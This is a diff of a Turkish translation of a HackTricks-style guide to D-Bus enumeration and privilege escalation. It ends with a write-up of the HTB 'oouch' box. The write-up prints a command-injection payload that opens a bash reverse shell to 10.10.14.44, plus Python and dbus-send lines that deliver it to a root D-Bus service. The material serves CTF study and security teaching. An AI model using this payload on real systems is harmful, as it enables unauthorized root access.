@@ -1,20 +1,20 @@
-# D-Bus Enumeration & Command Injection Privilege Escalation
+# <span class="translation-source-anchor" id="d-bus-enumeration--command-injection-privilege-escalation"></span>D-Bus Keşfi ve Komut Enjeksiyonuyla Yetki Yükseltme
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## **GUI numaralandırması**
+## <span class="translation-source-anchor" id="gui-numaralandırması"></span><span class="translation-source-anchor" id="gui-enumeration"></span>**GUI ile keşif**
 
-D-Bus, Ubuntu masaüstü ortamlarında süreçler arası iletişim (IPC) aracısı olarak kullanılır. Ubuntu'da aynı anda birden fazla message bus çalışır: öncelikle **ayrıcalıklı hizmetlerin sistem genelinde ilgili hizmetleri sunmak için kullandığı** system bus ve oturum açmış her kullanıcıya ait, yalnızca o kullanıcıyla ilgili hizmetleri sunan bir session bus. Burada öncelikli olarak system bus'a odaklanıyoruz; çünkü hedefimiz ayrıcalıkları yükseltmek olduğundan, bu bus daha yüksek ayrıcalıklarla (ör. root) çalışan hizmetlerle ilişkilidir. D-Bus mimarisinde her session bus için bir 'router' bulunur; bu router, istemcilerin iletişim kurmak istedikleri hizmet için belirttiği adrese göre istemci mesajlarını uygun hizmetlere yönlendirir.<sup>[[1]](#references)</sup>
+D-Bus, Ubuntu masaüstü ortamlarında süreçler arası iletişimin (IPC) aracısı olarak kullanılır. Ubuntu'da birden fazla mesaj veri yolunun eşzamanlı çalıştığı görülür: Başlıca **ayrıcalıklı servislerin sistem genelinde ilgili servisleri kullanıma sunmak için kullandığı** sistem veri yolu ve oturum açmış her kullanıcı için yalnızca o kullanıcıyı ilgilendiren servisleri kullanıma sunan bir oturum veri yolu. Amacımız yetkileri yükseltmek olduğundan, burada öncelikle daha yüksek ayrıcalıklarla (örneğin root olarak) çalışan servislerle ilişkili sistem veri yoluna odaklanıyoruz. D-Bus mimarisinde her oturum veri yolu için bir 'yönlendirici' bulunur; bu yönlendirici, istemci mesajlarını, istemcilerin iletişim kurmak istedikleri servis için belirttiği adrese göre uygun servislere iletir.<sup>[[1]](#references)</sup>
 
-D-Bus üzerindeki hizmetler, sundukları **nesneler** ve **arayüzler** ile tanımlanır. Nesneler, standart OOP dillerindeki sınıf örneklerine benzetilebilir; her örnek, benzersiz bir **nesne yolu** ile tanımlanır. Dosya sistemi yoluna benzeyen bu yol, hizmetin sunduğu her nesneyi benzersiz şekilde tanımlar. Araştırma amacıyla önemli bir arayüz, tek bir yöntemi (Introspect) bulunan **org.freedesktop.DBus.Introspectable** arayüzüdür. Bu yöntem, nesnenin desteklediği yöntemlerin, sinyallerin ve özelliklerin XML gösterimini döndürür. Burada özellikleri ve sinyalleri kapsam dışında tutup yöntemlere odaklanıyoruz.
+D-Bus üzerindeki servisler, kullanıma sundukları **nesneler** ve **arayüzler** ile tanımlanır. Nesneler, standart nesne yönelimli programlama dillerindeki sınıf örneklerine benzetilebilir; her örnek, bir **nesne yolu** ile benzersiz biçimde tanımlanır. Dosya sistemi yoluna benzeyen bu yol, servisin kullanıma sunduğu her nesneyi benzersiz biçimde tanımlar. Araştırma açısından önemli bir arayüz, Introspect adlı tek bir yöntemi bulunan **org.freedesktop.DBus.Introspectable** arayüzüdür. Bu yöntem, nesnenin desteklediği yöntemlerin, sinyallerin ve özelliklerin XML gösterimini döndürür; burada özellikler ve sinyaller dışarıda bırakılarak yöntemlere odaklanılır.
 
-D-Bus arayüzüyle iletişim kurmak için iki araç kullanıldı: D-Bus tarafından sunulan yöntemleri betiklerde kolayca çağırmaya yarayan **gdbus** adlı bir CLI aracı ve her bus'ta bulunan hizmetleri numaralandırıp her hizmetin içerdiği nesneleri görüntülemek için tasarlanmış Python tabanlı bir GUI aracı olan [**D-Feet**](https://wiki.gnome.org/Apps/DFeet).
+D-Bus arayüzüyle iletişim kurmak için iki araç kullanıldı: D-Bus tarafından kullanıma sunulan yöntemlerin betiklerden kolayca çağrılmasını sağlayan **gdbus** adlı bir CLI aracı ve her veri yolundaki mevcut servisleri keşfetmek ve her servisin içerdiği nesneleri görüntülemek için tasarlanmış, Python tabanlı bir GUI aracı olan [**D-Feet**](https://wiki.gnome.org/Apps/DFeet).
 
 ```bash
 sudo apt-get install d-feet
 ```
 
-**session bus**'ı kontrol ediyorsanız, önce mevcut adresi doğrulayın:
+**Oturum veriyolunu** kontrol ediyorsanız önce geçerli adresi doğrulayın:
 
 ```bash
 echo "$DBUS_SESSION_BUS_ADDRESS"
@@ -24,21 +24,21 @@ echo "$DBUS_SESSION_BUS_ADDRESS"
 
 ![https://unit42.paloaltonetworks.com/wp-content/uploads/2019/07/word-image-22.png](https://unit42.paloaltonetworks.com/wp-content/uploads/2019/07/word-image-22.png)
 
-İlk görselde, System Bus düğmesi seçildikten sonra özellikle vurgulanan **org.debin.apt** ile D-Bus system bus'a kayıtlı servisler gösteriliyor. D-Feet bu servisi nesneler için sorguluyor ve ikinci görselde seçilen nesnelere ait arayüzleri, method'ları, özellikleri ve sinyalleri görüntülüyor. Her method'un imzası da ayrıntılı olarak gösteriliyor.
+İlk görselde, System Bus düğmesi seçildikten sonra **org.debin.apt** özellikle vurgulanmış olarak D-Bus sistem veri yoluna kayıtlı servisler gösteriliyor. D-Feet, nesneleri bulmak için bu servisi sorgular; ikinci görselde görüldüğü gibi seçilen nesnelerin arayüzlerini, metotlarını, özelliklerini ve sinyallerini görüntüler. Her metodun imzası da ayrıntılı olarak gösterilir.
 
-Dikkat çeken bir özellik, servisin **process ID'sinin (pid)** ve **command line'ının** gösterilmesidir. Bu bilgiler, servisin yükseltilmiş ayrıcalıklarla çalışıp çalışmadığını doğrulamak için yararlıdır ve araştırma açısından önem taşır.
+Dikkat çekici bir özellik, servisin **işlem kimliğinin (pid)** ve **komut satırının** görüntülenmesidir. Bu bilgiler, servisin yükseltilmiş ayrıcalıklarla çalışıp çalışmadığını doğrulamak için yararlıdır ve araştırmanın konuyla ilgisi açısından önemlidir.
 
-**D-Feet method çağrısına da izin verir**: kullanıcılar parametre olarak Python ifadeleri girebilir; D-Feet bunları servise iletmeden önce D-Bus türlerine dönüştürür.
+**D-Feet, metotların çağrılmasına da olanak tanır**: Kullanıcılar parametre olarak Python ifadeleri girebilir; D-Feet bunları servise iletmeden önce D-Bus türlerine dönüştürür.
 
-Ancak bazı method'ları çağırmadan önce **kimlik doğrulaması gerektiğini** unutmayın. Amacımız zaten kimlik bilgileri olmadan ayrıcalıklarımızı yükseltmek olduğundan, bu method'ları göz ardı edeceğiz.
+Ancak **bazı metotların, çağrılabilmeleri için kimlik doğrulaması gerektirdiğini** unutmayın. Amacımız en başta kimlik bilgileri olmadan ayrıcalıklarımızı yükseltmek olduğundan bu metotları göz ardı edeceğiz.
 
-Ayrıca bazı servislerin, kullanıcının belirli eylemleri gerçekleştirmesine izin verilip verilmeyeceğini öğrenmek için org.freedeskto.PolicyKit1 adlı başka bir D-Bus servisini sorguladığını unutmayın.
+Ayrıca bazı servislerin, bir kullanıcının belirli işlemleri yapmasına izin verilip verilmemesi gerektiğini org.freedeskto.PolicyKit1 adlı başka bir D-Bus servisine sorduğunu unutmayın.
 
-## **Cmd line Enumeration**
+## <span class="translation-source-anchor" id="cmd-line-enumeration"></span>**Komut Satırından Listeleme**
 
-### Servis Nesnelerini Listeleme
+### <span class="translation-source-anchor" id="list-service-objects"></span>Servis Nesnelerini Listeleme
 
-Açık D-Bus arayüzlerini şu komutla listelemek mümkündür:
+Açık D-Bus arayüzlerini şu şekilde listelemek mümkündür:
 
 ```bash
 busctl list #List D-Bus interfaces
@@ -64,24 +64,24 @@ org.freedesktop.hostname1                - -               -                (act
 org.freedesktop.locale1                  - -               -                (activatable) -                         -
 ```
 
-**`(activatable)`** olarak işaretlenmiş servisler özellikle ilgi çekicidir; çünkü **henüz çalışmıyorlardır**, ancak bir bus isteğiyle ihtiyaç duyulduğunda başlatılabilirler. `busctl list` komutuyla yetinmeyin; bu adları çalıştıracakları gerçek binary’lerle eşleştirin.
+**`(activatable)`** olarak işaretlenmiş servisler özellikle ilgi çekicidir; çünkü **henüz çalışmıyorlardır**, ancak bir bus isteği onları gerektiğinde başlatabilir. `busctl list` ile yetinmeyin; bu adları çalıştıracakları gerçek ikili dosyalarla eşleştirin.
 
 ```bash
 ls -la /usr/share/dbus-1/system-services/ /usr/share/dbus-1/services/ 2>/dev/null
 grep -RInE '^(Name|Exec|User)=' /usr/share/dbus-1/system-services /usr/share/dbus-1/services 2>/dev/null
 ```
 
-Bu, etkinleştirilebilir bir ad için hangi `Exec=` yolunun hangi kimlik altında başlatılacağını hızla gösterir. İkili dosya veya yürütme zinciri zayıf korunuyorsa, etkin olmayan bir hizmet yine de ayrıcalık yükseltme yolu hâline gelebilir.
+Bu, etkinleştirilebilir bir ad için hangi `Exec=` yolunun başlayacağını ve hangi kimlikle çalışacağını hızlıca gösterir. İkili dosya veya onun çalıştırma zinciri yeterince korunmuyorsa etkin olmayan bir servis bile yetki yükseltme yolu hâline gelebilir.
 
-Ayrıcalıklı bir USB görüntüleme hizmeti için sistem veri yolu adını, görüntü yazma eylemine yönelik **etkin** politikayla ilişkilendirin. Eski bir üretici kuralı, yönetici Unix grubuna parola istemeden `ResultActive=yes` verebilir; mevcut hesabın bu gruba dahil olduğunu, oturumun etkin olduğunu, kuralın gerçekten yüklendiğini ve başka bir kuralla geçersiz kılınmadığını ve kurulu helper'ın arayan tarafından seçilen kaynak ve hedef yollarını hâlâ kabul ettiğini doğrulayın. Hizmet tanımlayıcısı veya eski bir paket sürümü tek başına rastgele dosyalara erişimi kanıtlamaz. Etkinleştirme tanımlayıcısının eksik olması, çalışan bir hizmetin zaten mevcut olmadığını da göstermez. Görüntü yazma yöntemini çağırmadan sabit politika ve hizmet dosyalarını inceleyin; [orijinal hizmet analizine](https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/) bakın.
+Ayrıcalıklı bir USB imaj yazma servisi için, sistem veri yolundaki adını imaj yazma eylemine ilişkin **etkin** politikayla ilişkilendirin. Eski bir üretici kuralı, yönetici yetkilerine sahip bir Unix grubuna parola istemeden `ResultActive=yes` verebilir; mevcut hesabın bu gruba ait olduğunu, oturumun etkin olduğunu, kuralın gerçekten yüklendiğini ve başka bir kuralla geçersiz kılınmadığını, ayrıca kurulu yardımcı programın çağıranın seçtiği kaynak ve hedef yolları hâlâ kabul ettiğini doğrulayın. Servis tanımlayıcısı veya yalnızca eski bir paket sürümü, dosyalara keyfî erişimin mümkün olduğunu kanıtlamaz. Etkinleştirme tanımlayıcısının bulunmaması da hâlihazırda çalışan bir servisin varlığını dışlamaz. İmaj yazma metodunu çağırmadan sabit politika ve servis dosyalarını inceleyin; [orijinal servis analizine](https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/) bakın.
 
-#### Bağlantılar
+#### <span class="translation-source-anchor" id="connections"></span>Bağlantılar
 
-[Vikipedi'den:](https://en.wikipedia.org/wiki/D-Bus) Bir süreç bir veri yoluna bağlantı kurduğunda, veri yolu bu bağlantıya _unique connection name_ adı verilen özel bir veri yolu adı atar. Bu tür veri yolu adları değiştirilemez; bağlantı var olduğu sürece değişmeyecekleri garanti edilir ve daha da önemlisi, veri yolunun ömrü boyunca yeniden kullanılamazlar. Bu, aynı süreç veri yoluna olan bağlantısını kapatıp yeni bir bağlantı oluştursa bile, o veri yoluna başka hiçbir bağlantıya böyle benzersiz bir bağlantı adı atanmayacağı anlamına gelir. Benzersiz bağlantı adlarını tanımak kolaydır; çünkü başka durumlarda yasak olan iki nokta karakteriyle başlarlar.<sup>[[4]](#references)</sup>
+[Wikipedia'dan:](https://en.wikipedia.org/wiki/D-Bus) Bir süreç bir veri yoluna bağlantı kurduğunda, veri yolu bağlantıya _benzersiz bağlantı adı_ denilen özel bir veri yolu adı atar. Bu tür veri yolu adları değişmezdir—bağlantı var olduğu sürece değişmeyecekleri garanti edilir—ve daha da önemlisi, veri yolunun kullanım ömrü boyunca yeniden kullanılamazlar. Bu, aynı süreç veri yoluyla bağlantısını kapatıp yeni bir bağlantı oluştursa bile, o veri yoluna başka hiçbir bağlantıya aynı benzersiz bağlantı adının atanmayacağı anlamına gelir. Benzersiz bağlantı adları, başka durumlarda kullanılmasına izin verilmeyen iki nokta üst üste karakteriyle başladıkları için kolayca tanınır.<sup>[[4]](#references)</sup>
 
-### Hizmet Nesnesi Bilgileri
+### <span class="translation-source-anchor" id="hizmet-nesnesi-bilgileri"></span><span class="translation-source-anchor" id="service-object-info"></span>Servis Nesnesi Bilgileri
 
-Ardından, arayüz hakkında şu komutla bilgi edinebilirsiniz:
+Ardından, arayüz hakkında şu komutla bazı bilgiler edinebilirsiniz:
 
 ```bash
 busctl status htb.oouch.Block #Get info of "htb.oouch.Block" interface
@@ -143,7 +143,7 @@ BoundingCapabilities=cap_chown cap_dac_override cap_dac_read_search
         cap_wake_alarm cap_block_suspend cap_audit_read
 ```
 
-Ayrıca bus adını ilgili `systemd` birimi ve çalıştırılabilir dosya yolu ile eşleştirin:
+Ayrıca bus adını ilgili `systemd` birimi ve yürütülebilir dosya yolu ile eşleştirin:
 
 ```bash
 systemctl status dbus-server.service --no-pager
@@ -151,11 +151,11 @@ systemctl cat dbus-server.service
 namei -l /root/dbus-server
 ```
 
-Bu, privesc sırasında önemli olan operasyonel soruyu yanıtlar: **Bir method call başarılı olursa, işlemi hangi gerçek binary ve unit gerçekleştirecek?**
+Bu, yetki yükseltme sırasında önemli olan operasyonel soruyu yanıtlar: **Bir metot çağrısı başarılı olursa eylemi hangi gerçek binary ve unit gerçekleştirecek?**
 
-### Bir Service Object'in Arayüzlerini Listeleme
+### <span class="translation-source-anchor" id="bir-service-objectin-arayüzlerini-listeleme"></span><span class="translation-source-anchor" id="list-interfaces-of-a-service-object"></span>Bir Servis Nesnesinin Arayüzlerini Listeleme
 
-Yeterli izne sahip olmanız gerekir.
+Yeterli izinlere sahip olmanız gerekir.
 
 ```bash
 busctl tree htb.oouch.Block #Get Interfaces of the service object
@@ -165,9 +165,9 @@ busctl tree htb.oouch.Block #Get Interfaces of the service object
     └─/htb/oouch/Block
 ```
 
-### Bir Servis Nesnesinin Arayüzünü İnceleme
+### <span class="translation-source-anchor" id="introspect-interface-of-a-service-object"></span>Bir Servis Nesnesinin Arayüzünü İnceleme
 
-Bu örnekte, `tree` parametresi kullanılarak keşfedilen en son arayüzün seçildiğine dikkat edin (_önceki bölüme bakın_):
+Bu örnekte `tree` parametresi kullanılarak keşfedilen en son arayüzün nasıl seçildiğine dikkat edin (_önceki bölüme bakın_):
 
 ```bash
 busctl introspect htb.oouch.Block /htb/oouch/Block #Get methods of the interface
@@ -187,22 +187,22 @@ org.freedesktop.DBus.Properties     interface -         -            -
 .PropertiesChanged                  signal    sa{sv}as  -            -
 ```
 
-`htb.oouch.Block` arayüzünün (ilgilendiğimiz arayüz) `.Block` metoduna dikkat edin. Diğer sütunlardaki “s” harfi, bir string beklediği anlamına gelebilir.
+`htb.oouch.Block` arayüzünün `.Block` metoduna (ilgilendiğimiz metoda) dikkat edin. Diğer sütunlardaki “s”, bir string beklendiği anlamına gelebilir.
 
-Tehlikeli bir şey denemeden önce, **okuma odaklı** veya başka bir düşük riskli metodu doğrulayın. Bu, yanlış sözdizimi, erişilebilir ancak reddedilmiş olma ya da erişilebilir ve izin verilmiş olma durumlarını net biçimde birbirinden ayırır.
+Tehlikeli bir şey denemeden önce **okuma odaklı** veya başka bir düşük riskli metodu doğrulayın. Böylece üç durumu net biçimde ayırt edebilirsiniz: yanlış sözdizimi, erişilebilir ancak izin verilmiyor veya erişilebilir ve izin veriliyor.
 
 ```bash
 busctl call org.freedesktop.login1 /org/freedesktop/login1 org.freedesktop.login1.Manager CanReboot
 gdbus call --system --dest org.freedesktop.login1 --object-path /org/freedesktop/login1 --method org.freedesktop.login1.Manager.CanReboot
 ```
 
-### D-Bus Yöntemlerini Politikalar ve Eylemlerle İlişkilendirme
+### <span class="translation-source-anchor" id="d-bus-yöntemlerini-politikalar-ve-eylemlerle-ilişkilendirme"></span><span class="translation-source-anchor" id="correlate-d-bus-methods-with-policies-and-actions"></span>D-Bus Metotlarını İlkeler ve Eylemlerle İlişkilendirin
 
-Introspection, **neleri** çağırabileceğinizi söyler; ancak bir çağrıya **neden** izin verildiğini veya reddedildiğini söylemez. Gerçek privesc triyajı için genellikle **üç katmanı** birlikte incelemeniz gerekir:
+Introspection, **neyi** çağırabileceğinizi söyler; ancak bir çağrıya **neden** izin verildiğini veya çağrının neden reddedildiğini söylemez. Gerçek bir yetki yükseltme ön incelemesi için genellikle **üç katmanı birlikte** incelemeniz gerekir:
 
-1. **Activation metadata** (`.service` files veya `SystemdService=`): Hangi ikilinin ve birimin gerçekten çalışacağını öğrenmek için.
-2. **D-Bus XML policy** (`/etc/dbus-1/system.d/`, `/usr/share/dbus-1/system.d/`): Kimlerin `own`, `send_destination` veya `receive_sender` kullanabileceğini öğrenmek için.
-3. **Polkit action files** (`/usr/share/polkit-1/actions/*.policy`): Varsayılan yetkilendirme modelini (`allow_active`, `allow_inactive`, `auth_admin`, `auth_self`, `org.freedesktop.policykit.imply`) öğrenmek için.
+1. **Etkinleştirme meta verileri** (`.service` dosyaları veya `SystemdService=`): Gerçekte hangi ikili dosyanın ve unit'in çalışacağını öğrenmek için.
+2. **D-Bus XML ilkesi** (`/etc/dbus-1/system.d/`, `/usr/share/dbus-1/system.d/`): Kimlerin `own`, `send_destination` veya `receive_sender` kullanabileceğini öğrenmek için.
+3. **Polkit eylem dosyaları** (`/usr/share/polkit-1/actions/*.policy`): Varsayılan yetkilendirme modelini (`allow_active`, `allow_inactive`, `auth_admin`, `auth_self`, `org.freedesktop.policykit.imply`) öğrenmek için.
 
 Yararlı komutlar:
 
@@ -213,22 +213,22 @@ grep -RInE 'allow_active|allow_inactive|auth_admin|auth_self|org\.freedesktop\.p
 pkaction --verbose
 ```
 
-Do **not** assume a D-Bus method and a Polkit action map 1:1. The same method may choose a different action depending on the object being modified or the runtime context. Therefore, the practical workflow is:
+Bir D-Bus metodu ile bir Polkit eylemi arasında **bire bir eşleme olduğunu varsaymayın**. Aynı metot, değiştirilen nesneye veya çalışma zamanı bağlamına göre farklı bir eylem seçebilir. Bu nedenle pratik iş akışı şöyledir:
 
 1. `busctl introspect` / `gdbus introspect`
-2. `pkaction --verbose` and grep the relevant `.policy` files
-3. low-risk live probes with `busctl call`, `gdbus call`, or `dbusmap --enable-probes --null-agent`
+2. `pkaction --verbose` ve ilgili `.policy` dosyalarında grep ile arama
+3. `busctl call`, `gdbus call` veya `dbusmap --enable-probes --null-agent` ile düşük riskli canlı yoklamalar
 
-Proxy or compatibility services deserve extra attention. A **root-running proxy** that forwards requests to another D-Bus service over its own pre-established connection can accidentally make the backend treat every request as coming from UID 0 unless the original caller identity is re-validated.<sup>[[3]](#references)</sup>
+Proxy veya uyumluluk servisleri ayrıca dikkat gerektirir. İstekleri önceden kurulmuş kendi bağlantısı üzerinden başka bir D-Bus servisine ileten **root olarak çalışan bir proxy**, özgün çağıranın kimliği yeniden doğrulanmadığı sürece arka uç servisin her isteği UID 0'dan gelmiş gibi değerlendirmesine istemeden yol açabilir.<sup>[[3]](#references)</sup>
 
-### İzleme/Yakalama Arayüzü
+### <span class="translation-source-anchor" id="izlemeyakalama-arayüzü"></span><span class="translation-source-anchor" id="monitorcapture-interface"></span>Arayüzü İzleme/Yakalama
 
-Yeterli ayrıcalıklarla (yalnızca `send_destination` ve `receive_sender` ayrıcalıkları yeterli değildir) bir **D-Bus iletişimini izleyebilirsiniz**.
+Yeterli ayrıcalıklarla (`send_destination` ve `receive_sender` ayrıcalıkları tek başına yeterli değildir) **bir D-Bus iletişimini izleyebilirsiniz**.
 
-Bir **iletişimi izlemek** için **root** olmanız gerekir. Root olduğunuz hâlde hâlâ sorun yaşıyorsanız [https://piware.de/2013/09/how-to-watch-system-d-bus-method-calls/](https://piware.de/2013/09/how-to-watch-system-d-bus-method-calls/) ve [https://wiki.ubuntu.com/DebuggingDBus](https://wiki.ubuntu.com/DebuggingDBus) sayfalarını inceleyin.
+Bir **iletişimi** **izlemek** için **root olmanız gerekir.** Root olmanıza rağmen hâlâ sorun yaşıyorsanız [https://piware.de/2013/09/how-to-watch-system-d-bus-method-calls/](https://piware.de/2013/09/how-to-watch-system-d-bus-method-calls/) ve [https://wiki.ubuntu.com/DebuggingDBus](https://wiki.ubuntu.com/DebuggingDBus) adreslerine bakın.
 
 > [!WARNING]
-> D-Bus yapılandırma dosyasını, root olmayan kullanıcıların iletişimi **dinlemesine izin verecek** şekilde nasıl yapılandıracağınızı biliyorsanız lütfen **benimle iletişime geçin**!
+> Bir D-Bus yapılandırma dosyasını, **root olmayan kullanıcıların iletişimi dinlemesine izin verecek** şekilde nasıl ayarlayacağınızı biliyorsanız lütfen **benimle iletişime geçin**!
 
 İzlemenin farklı yolları:
 
@@ -238,7 +238,7 @@ sudo busctl monitor #System level, even if this works you will only see messages
 sudo dbus-monitor --system #System level, even if this works you will only see messages you have permissions to see
 ```
 
-Aşağıdaki örnekte `htb.oouch.Block` arayüzü izlenir ve **mesaj "**_**lalalalal**_**" iletişim hatası nedeniyle gönderilir**:
+Aşağıdaki örnekte `htb.oouch.Block` arayüzü izlenir ve **mesaj "**_**lalalalal**_**" miscommunication aracılığıyla gönderilir**:
 
 ```bash
 busctl monitor htb.oouch.Block
@@ -259,22 +259,22 @@ Monitoring bus message stream.
   };
 ```
 
-Wireshark’in açabileceği bir **pcapng** dosyasına sonuçları kaydetmek için `monitor` yerine `capture` kullanabilirsiniz:
+Sonuçları Wireshark'ın açabileceği bir **pcapng** dosyasına kaydetmek için `monitor` yerine `capture` kullanabilirsiniz:
 
 ```bash
 sudo busctl capture htb.oouch.Block > dbus-htb.oouch.Block.pcapng
 sudo busctl capture > system-bus.pcapng
 ```
 
-#### Tüm gürültüyü filtreleme <a href="#filtering_all_the_noise" id="filtering_all_the_noise"></a>
+#### <span class="translation-source-anchor" id="tüm-gürültüyü-filtreleme"></span><span class="translation-source-anchor" id="filtering-all-the-noise"></span>Tüm gereksiz bilgileri filtreleme <a href="#filtering_all_the_noise" id="filtering_all_the_noise"></a>
 
-Bus üzerinde çok fazla bilgi varsa, şöyle bir match rule kullanın:
+Bus üzerinde çok fazla bilgi varsa aşağıdaki gibi bir eşleşme kuralı belirtin:
 
 ```bash
 dbus-monitor "type=signal,sender='org.gnome.TypingMonitor',interface='org.gnome.TypingMonitor'"
 ```
 
-Birden fazla kural belirtilebilir. Bir ileti kurallardan _herhangi biriyle_ eşleşirse ileti yazdırılır. Örneğin:
+Birden fazla kural belirtilebilir. Bir mesaj kurallardan _herhangi biriyle_ eşleşirse mesaj yazdırılır. Şöyle:
 
 ```bash
 dbus-monitor "type=error" "sender=org.freedesktop.SystemToolsBackends"
@@ -284,15 +284,15 @@ dbus-monitor "type=error" "sender=org.freedesktop.SystemToolsBackends"
 dbus-monitor "type=method_call" "type=method_return" "type=error"
 ```
 
-Daha fazla bilgi için [D-Bus belgelerine](http://dbus.freedesktop.org/doc/dbus-specification.html) bakın; burada eşleşme kuralı sözdizimi açıklanıyor.<sup>[[7]](#references)</sup>
+Eşleşme kuralı sözdizimi hakkında daha fazla bilgi için [D-Bus belgelerine](http://dbus.freedesktop.org/doc/dbus-specification.html) bakın.<sup>[[7]](#references)</sup>
 
-### Daha Fazla
+### <span class="translation-source-anchor" id="daha-fazla"></span><span class="translation-source-anchor" id="more"></span>Daha Fazlası
 
-`busctl` daha da fazla seçeneğe sahiptir, [**hepsini burada bulabilirsiniz**](https://www.freedesktop.org/software/systemd/man/busctl.html).
+`busctl` çok daha fazla seçeneğe sahiptir; [**hepsini burada bulabilirsiniz**](https://www.freedesktop.org/software/systemd/man/busctl.html).
 
-## **Savunmasız Senaryo**
+## <span class="translation-source-anchor" id="savunmasız-senaryo"></span><span class="translation-source-anchor" id="vulnerable-scenario"></span>**Güvenlik Açığı Bulunan Senaryo**
 
-HTB'deki "oouch" host'u içinde **qtc** kullanıcısı olarak, _/etc/dbus-1/system.d/htb.oouch.Block.conf_ konumunda bulunan **beklenmedik bir D-Bus yapılandırma dosyası** bulabilirsiniz:
+**HTB'deki "oouch" ana makinesinde bulunan qtc kullanıcısı olarak**, _/etc/dbus-1/system.d/htb.oouch.Block.conf_ konumunda **beklenmedik bir D-Bus yapılandırma dosyası** bulabilirsiniz:
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?> <!-- -*- XML -*- -->
@@ -315,9 +315,9 @@ HTB'deki "oouch" host'u içinde **qtc** kullanıcısı olarak, _/etc/dbus-1/syst
 </busconfig>
 ```
 
-Önceki yapılandırma notundan, bu D-BUS iletişimi üzerinden bilgi gönderip almak için `root` veya `www-data` kullanıcısı olmanız gerektiğini unutmayın.
+Önceki yapılandırmadan, bu D-BUS iletişimi üzerinden **bilgi gönderip almak için `root` veya `www-data` kullanıcısı olmanız gerektiğini** unutmayın.
 
-Docker container **aeb4525789d8** içinde **qtc** kullanıcısı olarak _/code/oouch/routes.py_ dosyasında D-BUS ile ilgili kod bulabilirsiniz. İlgi çekici kod şu şekildedir:
+Docker konteyneri **aeb4525789d8** içinde **qtc** kullanıcısı olarak, _/code/oouch/routes.py._ dosyasında D-BUS ile ilgili bazı kodlar bulabilirsiniz. İlgili kod şudur:
 
 ```python
 if primitive_xss.search(form.textfield.data):
@@ -331,14 +331,14 @@ if primitive_xss.search(form.textfield.data):
         return render_template('hacker.html', title='Hacker')
 ```
 
-Gördüğünüz gibi, bir **D-Bus interface'e bağlanıyor** ve **"Block" fonksiyonuna** "client_ip" değerini gönderiyor.
+Gördüğünüz gibi, **bir D-Bus arayüzüne bağlanıyor** ve **"Block" fonksiyonuna** "client_ip" değerini gönderiyor.
 
-D-Bus bağlantısının diğer tarafında çalışan, C ile derlenmiş bir binary bulunuyor. Bu kod, D-Bus bağlantısında **IP adresini dinliyor ve verilen IP adresini engellemek için `system` fonksiyonunu kullanarak iptables'ı çağırıyor**.\
-**`system` çağrısı bilerek command injection'a açık bırakılmıştır**, bu nedenle aşağıdaki gibi bir payload reverse shell oluşturur: `;bash -c 'bash -i >& /dev/tcp/10.10.14.44/9191 0>&1' #`
+D-Bus bağlantısının diğer tarafında çalışan, C ile derlenmiş bir ikili dosya var. Bu kod, D-Bus bağlantısında **IP adresini dinliyor** ve verilen IP adresini engellemek için **`system` fonksiyonu aracılığıyla iptables'ı çağırıyor**.\
+**`system` çağrısı, komut enjeksiyonuna karşı bilerek savunmasız bırakılmıştır**; dolayısıyla aşağıdaki gibi bir payload reverse shell oluşturacaktır: `;bash -c 'bash -i >& /dev/tcp/10.10.14.44/9191 0>&1' #`
 
-### Exploit edin
+### <span class="translation-source-anchor" id="exploit-edin"></span><span class="translation-source-anchor" id="exploit-it"></span>Bunu istismar edin
 
-Bu sayfanın sonunda D-Bus uygulamasının **tam C kodunu** bulabilirsiniz. Kodun 91-97. satırları arasında **`D-Bus object path`** ve **`interface name`** değerlerinin nasıl **kaydedildiğini** görebilirsiniz. Bu bilgiler, D-Bus bağlantısına bilgi göndermek için gereklidir:
+Bu sayfanın sonunda **D-Bus uygulamasının eksiksiz C kodunu** bulabilirsiniz. Kodun 91-97. satırlarında **`D-Bus object path` değerinin** **ve `interface name` değerinin** nasıl **kaydedildiğini** görebilirsiniz. Bu bilgiler, D-Bus bağlantısına bilgi göndermek için gerekli olacaktır:
 
 ```c
         /* Install the object */
@@ -350,7 +350,7 @@ Bu sayfanın sonunda D-Bus uygulamasının **tam C kodunu** bulabilirsiniz. Kodu
                                      NULL);
 ```
 
-Ayrıca, 57. satırda bu D-Bus iletişimi için **kaydedilmiş tek yöntemin** `Block` olarak adlandırıldığını görebilirsiniz (_**Bu nedenle, sonraki bölümde payload'lar `htb.oouch.Block` service object'ine, `/htb/oouch/Block` interface'ine ve `Block` method adına gönderilecek**_):
+Ayrıca, 57. satırda bu D-Bus iletişimi için **kayıtlı olan tek metodun** `Block` olduğunu görebilirsiniz (_**Bu nedenle, aşağıdaki bölümde payload'lar `htb.oouch.Block` servis nesnesine, `/htb/oouch/Block` arayüzüne ve `Block` adlı metoda gönderilecek**_):
 
 ```c
 SD_BUS_METHOD("Block", "s", "s", method_block, SD_BUS_VTABLE_UNPRIVILEGED),
@@ -358,7 +358,7 @@ SD_BUS_METHOD("Block", "s", "s", method_block, SD_BUS_VTABLE_UNPRIVILEGED),
 
 #### Python
 
-Aşağıdaki python kodu, payload'ı `block_iface.Block(runme)` aracılığıyla D-Bus bağlantısındaki `Block` metoduna gönderir (_önceki kod parçasından çıkarıldığını unutmayın_):
+Aşağıdaki Python kodu, payload'u `block_iface.Block(runme)` aracılığıyla D-Bus bağlantısındaki `Block` metoduna gönderir (_önceki kod parçasından çıkarıldığını unutmayın_):
 
 ```python
 import dbus
@@ -370,22 +370,22 @@ response = block_iface.Block(runme)
 bus.close()
 ```
 
-#### busctl and dbus-send
+#### <span class="translation-source-anchor" id="busctl-and-dbus-send"></span>busctl ve dbus-send
 
 ```bash
 dbus-send --system --print-reply --dest=htb.oouch.Block /htb/oouch/Block htb.oouch.Block.Block string:';pring -c 1 10.10.14.44 #'
 ```
 
 - `dbus-send`, “Message Bus”a mesaj göndermek için kullanılan bir araçtır.
-- Message Bus – Uygulamalar arasındaki iletişimi kolaylaştırmak için sistemlerin kullandığı bir yazılımdır. Message Queue ile ilişkilidir (mesajlar sıralı biçimde dizilir), ancak Message Bus’ta mesajlar abonelik modeliyle ve çok hızlı gönderilir.
-- “-system” etiketi, bunun varsayılan olarak bir session mesajı değil, sistem mesajı olduğunu belirtir.
